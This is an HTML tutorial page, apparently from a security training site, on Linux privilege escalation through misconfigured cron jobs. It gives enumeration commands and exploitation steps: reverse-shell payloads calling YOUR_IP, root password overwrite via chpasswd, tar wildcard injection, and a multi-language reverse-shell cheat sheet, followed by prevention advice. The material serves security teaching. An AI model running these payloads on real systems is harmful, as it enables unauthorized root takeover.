@@ -1,0 +1,917 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Cron Jobs Privilege Escalation - CYBRED Academy</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+/* Scrollbar width */
+::-webkit-scrollbar {
+    width: 6px;
+    height: 6px;
+}
+
+/* Track */
+::-webkit-scrollbar-track {
+    background: transparent;
+}
+
+/* Thumb */
+::-webkit-scrollbar-thumb {
+    background: #ff2b2b;
+    border-radius: 999px;
+}
+
+/* Hover */
+::-webkit-scrollbar-thumb:hover {
+    background: #ff4040;
+}
+
+*{
+    margin:0;
+    padding:0;
+    box-sizing:border-box;
+}
+
+html{
+    scroll-behavior:smooth;
+}
+
+body{
+    font-family:'Inter',sans-serif;
+    background:#050505;
+    color:#fff;
+    overflow-x:hidden;
+}
+
+.container{
+    width:min(1200px,92%);
+    margin:auto;
+}
+
+section{
+    padding:80px 0;
+}
+
+.section-title{
+    text-align:center;
+    margin-bottom:50px;
+}
+
+.section-title h2{
+    font-size:2.3rem;
+    color:#ff2b2b;
+    margin-bottom:10px;
+}
+
+.section-title p{
+    color:#bbb;
+}
+
+/* Navbar */
+
+.navbar{
+    position:fixed;
+    top:0;
+    left:0;
+    width:100%;
+    z-index:1000;
+    background:rgba(5,5,5,.95);
+    backdrop-filter:blur(10px);
+    border-bottom:1px solid #151515;
+}
+
+.nav-container{
+    width:min(1200px,92%);
+    margin:auto;
+    display:flex;
+    justify-content:space-between;
+    align-items:center;
+    height:75px;
+}
+
+.nav-logo img{
+    height:80px;
+    width:auto;
+    display:block;
+}
+
+.nav-links{
+    display:flex;
+    gap:25px;
+}
+
+.nav-links a{
+    color:#fff;
+    text-decoration:none;
+    transition:.3s;
+    font-weight:600;
+}
+
+.nav-links a:hover{
+    color:#ff2b2b;
+}
+
+.hero{
+    padding-top:100px !important;
+}
+
+@media(max-width:768px){
+
+    .nav-container{
+        flex-direction:column;
+        height:auto;
+        padding:15px 0;
+        gap:10px;
+    }
+
+    .nav-links{
+        gap:15px;
+        flex-wrap:wrap;
+        justify-content:center;
+    }
+
+    .nav-links a{
+        font-size:.95rem;
+    }
+
+}
+
+.hero{
+    min-height:100vh;
+    display:flex;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:
+    radial-gradient(circle at center,
+    rgba(255,0,0,.18),
+    transparent 45%),
+    #050505;
+}
+
+.hero-icon{
+    font-size:5rem;
+    margin-bottom:30px;
+    display:block;
+}
+
+.hero h1{
+    font-size:clamp(2.5rem,5vw,4.5rem);
+    margin-bottom:20px;
+}
+
+.hero p{
+    max-width:850px;
+    margin:auto;
+    color:#d0d0d0;
+    font-size:1.1rem;
+    line-height:2;
+}
+
+.cards{
+    display:grid;
+    grid-template-columns:repeat(auto-fit,minmax(320px,1fr));
+    gap:25px;
+}
+
+.card{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:25px;
+    transition:.3s;
+}
+
+.card:hover{
+    transform:translateY(-6px);
+    border-color:#ff2b2b;
+}
+
+.card h3{
+    color:#ff2b2b;
+    margin-bottom:15px;
+    font-size:1.4rem;
+}
+
+.card p{
+    color:#ddd;
+    line-height:1.9;
+    margin-bottom:15px;
+}
+
+.card ul{
+    padding-right:0;
+    padding-left:20px;
+    list-style-type:none;
+}
+
+.card li{
+    margin-bottom:10px;
+    color:#ddd;
+    position:relative;
+    padding-left:20px;
+}
+
+.card li::before{
+    content:"▸";
+    position:absolute;
+    left:0;
+    color:#ff2b2b;
+}
+
+.highlight{
+    background:#0d0d0d;
+}
+
+.code-block{
+    background:#000;
+    border:1px solid #222;
+    border-radius:12px;
+    padding:20px;
+    margin:20px 0;
+    overflow-x:auto;
+}
+
+.code-block pre{
+    font-family:'Courier New',monospace;
+    font-size:0.9rem;
+    color:#00ff00;
+    line-height:1.8;
+}
+
+.code-label{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    padding:4px 12px;
+    border-radius:6px;
+    font-size:0.8rem;
+    font-weight:600;
+    margin-bottom:10px;
+}
+
+.step-number{
+    display:inline-block;
+    background:#ff2b2b;
+    color:#fff;
+    width:35px;
+    height:35px;
+    border-radius:50%;
+    text-align:center;
+    line-height:35px;
+    font-weight:700;
+    margin-left:10px;
+}
+
+.warning-box{
+    background:rgba(255,43,43,0.1);
+    border-left:4px solid #ff2b2b;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.warning-box strong{
+    color:#ff2b2b;
+    display:block;
+    margin-bottom:8px;
+}
+
+.note-box{
+    background:rgba(255,255,255,0.05);
+    border-left:4px solid #666;
+    padding:20px;
+    border-radius:8px;
+    margin:20px 0;
+}
+
+.note-box strong{
+    color:#fff;
+    display:block;
+    margin-bottom:8px;
+}
+
+footer{
+    text-align:center;
+    padding:30px;
+    border-top:1px solid #111;
+    color:#777;
+}
+
+@media(max-width:768px){
+
+    section{
+        padding:60px 0;
+    }
+
+    .hero{
+        min-height:auto;
+        padding:70px 0;
+    }
+
+    .hero-icon{
+        font-size:3.5rem;
+    }
+
+    .hero p{
+        font-size:1rem;
+    }
+
+    .section-title h2{
+        font-size:1.8rem;
+    }
+
+}
+
+.toc{
+    background:#111;
+    border:1px solid #222;
+    border-radius:18px;
+    padding:30px;
+    margin-bottom:40px;
+}
+
+.toc h3{
+    color:#ff2b2b;
+    margin-bottom:20px;
+    font-size:1.5rem;
+}
+
+.toc ul{
+    list-style-type:none;
+}
+
+.toc li{
+    margin-bottom:12px;
+}
+
+.toc a{
+    color:#ddd;
+    text-decoration:none;
+    transition:.3s;
+    display:block;
+    padding:8px 15px;
+    border-radius:8px;
+}
+
+.toc a:hover{
+    background:#1a1a1a;
+    color:#ff2b2b;
+    padding-left:25px;
+}
+
+</style>
+</head>
+
+<body>
+    <nav class="navbar">
+        <div class="nav-container">
+            <a href="#top" class="nav-logo">
+                <img src="CYBRED.png" alt="CYBRED">
+            </a>
+            <div class="nav-links">
+                <a href="#concept">Concept</a>
+                <a href="#enumeration">Enumeration</a>
+                <a href="#exploitation">Exploitation</a>
+                <a href="#summary">Summary</a>
+            </div>
+        </div>
+    </nav>
+
+<!-- HERO -->
+
+<section class="hero" id="top">
+    <div class="container">
+        <span class="hero-icon">⏰</span>
+        <h1>Cron Jobs Privilege Escalation</h1>
+        <p>
+            A comprehensive guide to exploiting misconfigured cron jobs for privilege escalation in Linux.
+            Learn how attackers abuse scheduled tasks running with root privileges to gain full system access
+            through writable scripts, deleted tasks, and wildcard injection.
+        </p>
+    </div>
+</section>
+
+<!-- TABLE OF CONTENTS -->
+
+<section>
+    <div class="container">
+        <div class="toc">
+            <h3>📑 Table of Contents</h3>
+            <ul>
+                <li><a href="#concept">1. Understanding Cron Jobs</a></li>
+                <li><a href="#enumeration">2. Enumeration & Discovery</a></li>
+                <li><a href="#exploitation">3. Step-by-Step Exploitation</a></li>
+                <li><a href="#summary">4. Summary & Best Practices</a></li>
+            </ul>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 1: CONCEPT -->
+
+<section id="concept">
+    <div class="container">
+        <div class="section-title">
+            <h2>1. Understanding Cron Jobs</h2>
+            <p>How scheduled tasks work in Linux</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📚 What are Cron Jobs?</h3>
+                <p>
+                    Cron jobs are used to run scripts or binaries at specific times. By default, they run with the
+                    privileges of their owners and not the current user. While properly configured cron jobs are not
+                    inherently vulnerable, they can provide a privilege escalation vector under some conditions.
+                </p>
+                <p>
+                    If there is a scheduled task that runs with root privileges and you can change the script that
+                    will be run, then your script will run with root privileges.
+                </p>
+                <div class="note-box">
+                    <strong>💡 Key Concept</strong>
+                    Cron job configurations are stored as crontabs (cron tables) to see the next time and date the
+                    task will run. Each user on the system has their crontab file and can run specific tasks whether
+                    they are logged in or not.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🕐 Cron Syntax</h3>
+                <p>
+                    Understanding the cron timing format is essential for identifying when tasks run:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">Cron Format</span>
+<pre># .---------------- minute (0 - 59)
+# |  .------------- hour (0 - 23)
+# |  |  .---------- day of month (1 - 31)
+# |  |  |  .------- month (1 - 12) OR jan,feb,mar,apr ...
+# |  |  |  |  .---- day of week (0 - 6) (Sunday=0 or 7)
+# |  |  |  |  |
+# *  *  *  *  * user-name command to be executed</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Examples</span>
+<pre>* * * * *    → Every minute
+0 * * * *    → Every hour (at minute 0)
+0 0 * * *    → Every day at midnight
+0 0 * * 0    → Every Sunday at midnight
+*/5 * * * *  → Every 5 minutes</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 The Vulnerability</h3>
+                <p>
+                    The goal will be to find a cron job set by root and have it run our script, ideally a shell.
+                    While CTF machines can have cron jobs running every minute or every 5 minutes, you will more
+                    often see tasks that run daily, weekly, or monthly in penetration test engagements.
+                </p>
+                <div class="warning-box">
+                    <strong>⚠️ Critical Condition</strong>
+                    The vulnerability exists when:
+                    <ul style="margin-top:10px;">
+                        <li>A cron job runs with root privileges</li>
+                        <li>You have write access to the script being executed</li>
+                        <li>OR the script is deleted but cron job still exists</li>
+                        <li>OR the script uses wildcards with commands like tar</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 2: ENUMERATION -->
+
+<section class="highlight" id="enumeration">
+    <div class="container">
+        <div class="section-title">
+            <h2>2. Enumeration & Discovery</h2>
+            <p>Finding cron jobs and vulnerable scripts</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>📍 Cron Job Locations</h3>
+                <p>
+                    While a lot of the time you will find cron jobs in <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/crontab</code>,
+                    this is not the only place where they can be defined. Check all these locations:
+                </p>
+                <ul>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/crontab</code> - System-wide crontab</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/cron.d/</code> - Drop-in crontab fragments (used by packages)</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/cron.hourly/</code> - Scripts run once per hour</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/cron.daily/</code> - Scripts run once per day</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/cron.weekly/</code> - Scripts run once per week</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/cron.monthly/</code> - Scripts run once per month</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/var/spool/cron/crontabs/</code> - User's personal crontabs (Debian/Ubuntu)</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Reading System Crontab</h3>
+                <p>
+                    Any user can read the file keeping system-wide cron jobs under /etc/crontab:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre>cat /etc/crontab</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Example Output</span>
+<pre># /etc/crontab: system-wide crontab
+SHELL=/bin/sh
+PATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+
+# Example of job definition:
+17 *    * * *   root    cd / && run-parts --report /etc/cron.hourly
+25 6    * * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.daily )
+47 6    * * 7   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.weekly )
+52 6    1 * *   root    test -x /usr/sbin/anacron || ( cd / && run-parts --report /etc/cron.monthly )
+
+* * * * * root /home/john/Desktop/backup.sh</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🛠️ Essential Enumeration Commands</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Check system-wide crontab
+cat /etc/crontab
+
+# List all cron.d entries
+ls -la /etc/cron.d/
+
+# Check hourly/daily/weekly/monthly scripts
+ls -la /etc/cron.hourly/
+ls -la /etc/cron.daily/
+ls -la /etc/cron.weekly/
+ls -la /etc/cron.monthly/
+
+# View current user's crontab
+crontab -l
+
+# List all users' crontabs (requires root)
+for user in $(cut -f1 -d: /etc/passwd); do 
+    echo "=== $user ==="; 
+    crontab -u $user -l 2>/dev/null; 
+done
+
+# Find all crontab-related files
+find /etc /var /usr -name "*cron*" 2>/dev/null</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Identifying Writable Scripts</h3>
+                <p>
+                    After finding cron jobs, check if you can modify the scripts they execute:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Check script permissions
+ls -la /home/john/Desktop/backup.sh
+
+# Example output showing world-writable script:
+-rwxrwxrwx 1 root root 142 Apr 28 14:23 backup.sh
+
+# Find all writable files
+find / -writable -type f 2>/dev/null | grep -v "/proc" | grep -v "/sys"</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Tip</strong>
+                    If the script is world-writable (rwxrwxrwx) or your user owns it, you can modify it to
+                    execute arbitrary commands with the privileges of the cron job owner (usually root).
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SECTION 3: EXPLOITATION -->
+
+<section id="exploitation">
+    <div class="container">
+        <div class="section-title">
+            <h2>3. Step-by-Step Exploitation</h2>
+            <p>Three main attack vectors for cron job exploitation</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Attack 1: Modify Writable Script</h3>
+                <p>
+                    If you have write access to a script executed by a root cron job, you can replace it with
+                    a reverse shell payload.
+                </p>
+                <p><strong>Example Scenario:</strong> backup.sh runs every minute as root:</p>
+                <div class="code-block">
+                    <span class="code-label">Cron Entry</span>
+<pre>* * * * * root /home/john/Desktop/backup.sh</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Check permissions
+ls -la backup.sh
+# Output: -rwxrwxrwx 1 root root 142 backup.sh
+
+# Read original script
+cat backup.sh
+# Output: Simple backup script for prices.xls
+
+# Replace with reverse shell
+cat > backup.sh << 'EOF'
+#!/bin/bash
+bash -i >& /dev/tcp/YOUR_IP/6666 0>&1
+EOF
+
+# Make it executable
+chmod +x backup.sh</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">1</span> Start Listener on Attacker</h3>
+                <p>
+                    On your attacking machine, start a listener to receive the reverse shell connection:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">Attacker Machine</span>
+<pre>nc -nlvp 6666
+listening on [any] 6666 ...</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3><span class="step-number">2</span> Wait for Cron Execution</h3>
+                <p>
+                    Wait for the cron job to execute (up to 1 minute for * * * * * schedule):
+                </p>
+                <div class="code-block">
+                    <span class="code-label">Attacker Machine</span>
+<pre>connect to [YOUR_IP] from (UNKNOWN) [10.130.176.105] 43550
+bash: cannot set terminal process group (4483): Inappropriate ioctl for device
+bash: no job control in this shell
+
+root@targetsystem:~# id
+uid=0(root) gid=0(root) groups=0(root)</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>✅ Success!</strong>
+                    You now have a root shell! The cron job executed your modified script with root privileges,
+                    giving you full administrative access to the system.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Attack 2: Deleted Script Exploitation</h3>
+                <p>
+                    System administrators sometimes delete scripts but forget to remove the cron job. If the
+                    script path is not absolute, cron will search in PATH directories.
+                </p>
+                <div class="code-block">
+                    <span class="code-label">Cron Entry</span>
+<pre># Script deleted but cron job remains!
+PATH=/home/user:/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin
+* * * * * root antivirus.sh</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Verify script doesn't exist
+locate antivirus.sh
+# Output: (empty - script was deleted)
+
+# Create malicious script in writable PATH directory
+cat > /home/user/antivirus.sh << 'EOF'
+#!/bin/bash
+bash -i >& /dev/tcp/YOUR_IP/7777 0>&1
+EOF
+
+chmod +x /home/user/antivirus.sh
+
+# Start listener
+nc -nlvp 7777</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 Why This Works</strong>
+                    Cron searches PATH for "antivirus.sh". Since /home/user is in PATH and you created the
+                    script there, cron will execute your malicious script as root!
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Attack 3: Change Root Password</h3>
+                <p>
+                    Instead of a reverse shell, you can change the root password directly:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Add this line to the vulnerable script
+echo "root:newpass" | chpasswd
+
+# Wait for cron job to execute
+# Then login as root
+su root
+Password: newpass</pre>
+                </div>
+                <div class="warning-box">
+                    <strong>⚠️ Warning</strong>
+                    This method is noisy and changes the root password, which might alert system administrators.
+                    Reverse shells are preferred for stealth during penetration testing engagements.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🎯 Attack 4: Wildcard Injection</h3>
+                <p>
+                    If the cron script uses commands with wildcards (tar, 7z, rsync, etc.), you can exploit
+                    the wildcard feature:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">Vulnerable Script</span>
+<pre>#!/bin/bash
+cd /home/user/backups
+tar -cf backup.tar *</pre>
+                </div>
+                <div class="code-block">
+                    <span class="code-label">Exploit</span>
+<pre># Create checkpoint files in the target directory
+cd /home/user/backups
+
+# Create checkpoint file
+echo "cp /bin/bash /tmp/rootbash" > /tmp/shell.sh
+chmod +x /tmp/shell.sh
+
+# Create tar checkpoint arguments as filenames
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh /tmp/shell.sh"
+
+# Wait for cron to run tar
+# tar will interpret these as arguments!
+
+# After execution, /tmp/rootbash will exist with SUID
+/tmp/rootbash -p</pre>
+                </div>
+                <div class="note-box">
+                    <strong>💡 GTFOBins</strong>
+                    Visit <a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a> and
+                    check the "SUID" or "Sudo" sections for tar, rsync, find, and other commands that support
+                    wildcards to find more exploitation methods.
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>🔧 Reverse Shell Alternatives</h3>
+                <p>
+                    The command syntax will vary depending on the available tools on the target system:
+                </p>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Bash (most common)
+bash -i >& /dev/tcp/YOUR_IP/PORT 0>&1
+
+# Netcat (if -e is supported)
+nc YOUR_IP PORT -e /bin/bash
+
+# Netcat (without -e)
+rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc YOUR_IP PORT >/tmp/f
+
+# Python
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",PORT));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+
+# Perl
+perl -e 'use Socket;$i="YOUR_IP";$p=PORT;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+
+# PHP
+php -r '$sock=fsockopen("YOUR_IP",PORT);exec("/bin/sh -i <&3 >&3 2>&3");'
+
+# Ruby
+ruby -rsocket -e'f=TCPSocket.open("YOUR_IP",PORT).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'</pre>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- SUMMARY -->
+
+<section class="highlight" id="summary">
+    <div class="container">
+        <div class="section-title">
+            <h2>Summary & Best Practices</h2>
+            <p>Key takeaways and prevention strategies</p>
+        </div>
+
+        <div class="cards">
+            <div class="card">
+                <h3>🎯 Key Takeaways</h3>
+                <ul>
+                    <li>Always check <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/etc/crontab</code> and all cron directories</li>
+                    <li>Look for scripts with write permissions that run as root</li>
+                    <li>Check for deleted scripts with remaining cron jobs</li>
+                    <li>Understand the script's function before exploiting it</li>
+                    <li>Prefer reverse shells over password changes for stealth</li>
+                    <li>Check for wildcard injection in tar, rsync, find commands</li>
+                    <li>Crontab is always worth checking - it can lead to easy wins</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🛡️ Prevention Strategies</h3>
+                <ul>
+                    <li>Use absolute paths in cron jobs (e.g., <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">/usr/local/bin/script.sh</code>)</li>
+                    <li>Set proper file permissions on scripts (700 or 750)</li>
+                    <li>Remove cron jobs when scripts are deleted</li>
+                    <li>Avoid using wildcards with tar, rsync in cron jobs</li>
+                    <li>Regularly audit crontab files and scripts</li>
+                    <li>Use systemd timers instead of cron for better control</li>
+                    <li>Implement file integrity monitoring on cron scripts</li>
+                </ul>
+                <div class="code-block">
+                    <span class="code-label">Secure Cron Entry</span>
+<pre># BAD - uses wildcard, relative path
+* * * * * root tar -cf /backup/archive.tar /home/user/data/*
+
+# GOOD - absolute path, no wildcards
+* * * * * root /usr/local/bin/backup-script.sh</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📚 Essential Commands</h3>
+                <ul>
+                    <li><strong>View crontab:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">cat /etc/crontab</code></li>
+                    <li><strong>List cron directories:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ls -la /etc/cron.*/</code></li>
+                    <li><strong>Check script permissions:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ls -la /path/to/script.sh</code></li>
+                    <li><strong>Find writable files:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">find / -writable -type f 2>/dev/null</code></li>
+                    <li><strong>Start listener:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">nc -nlvp PORT</code></li>
+                    <li><strong>View running processes:</strong> <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">ps aux | grep cron</code></li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🚨 Common Mistakes to Avoid</h3>
+                <ul>
+                    <li>Don't forget to make your reverse shell script executable (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">chmod +x</code>)</li>
+                    <li>Verify the cron job timing - some run daily/weekly, not every minute</li>
+                    <li>Check if netcat supports <code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">-e</code> flag (many modern versions don't)</li>
+                    <li>Test your reverse shell syntax before deploying</li>
+                    <li>Don't forget to escape special characters in payloads</li>
+                    <li>Always verify you have root access after exploitation (<code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">id</code> command)</li>
+                    <li>Consider the impact on system integrity in real engagements</li>
+                </ul>
+            </div>
+
+            <div class="card">
+                <h3>🔍 Advanced Enumeration</h3>
+                <div class="code-block">
+                    <span class="code-label">bash</span>
+<pre># Monitor cron execution in real-time
+tail -f /var/log/syslog | grep CRON
+
+# Find all cron-related files
+find / -name "*cron*" -o -name "*crontab*" 2>/dev/null
+
+# Check anacron (runs missed jobs)
+cat /etc/anacrontab
+
+# View systemd timers (modern alternative to cron)
+systemctl list-timers --all
+
+# Check running cron service
+systemctl status cron
+systemctl status crond
+
+# Find scripts executed by cron
+grep -r "bash\|sh\|python" /etc/cron.* 2>/dev/null</pre>
+                </div>
+            </div>
+
+            <div class="card">
+                <h3>📖 Additional Resources</h3>
+                <ul>
+                    <li><a href="https://gtfobins.github.io" target="_blank" style="color:#ff2b2b;">GTFOBins</a> - Wildcard exploitation techniques</li>
+                    <li><a href="https://crontab.guru" target="_blank" style="color:#ff2b2b;">Crontab Guru</a> - Online cron expression editor</li>
+                    <li><a href="https://highon.coffee/blog/reverse-shell-cheat-sheet/" target="_blank" style="color:#ff2b2b;">Reverse Shell Cheat Sheet</a></li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">man crontab</code> - Cron documentation</li>
+                    <li><code style="background:#222;padding:2px 6px;border-radius:4px;color:#ff2b2b;">man cron</code> - Cron daemon documentation</li>
+                </ul>
+            </div>
+        </div>
+    </div>
+</section>
+
+<footer>
+    CYBRED Academy © 2026
+</footer>
+
+</body>
+</html>
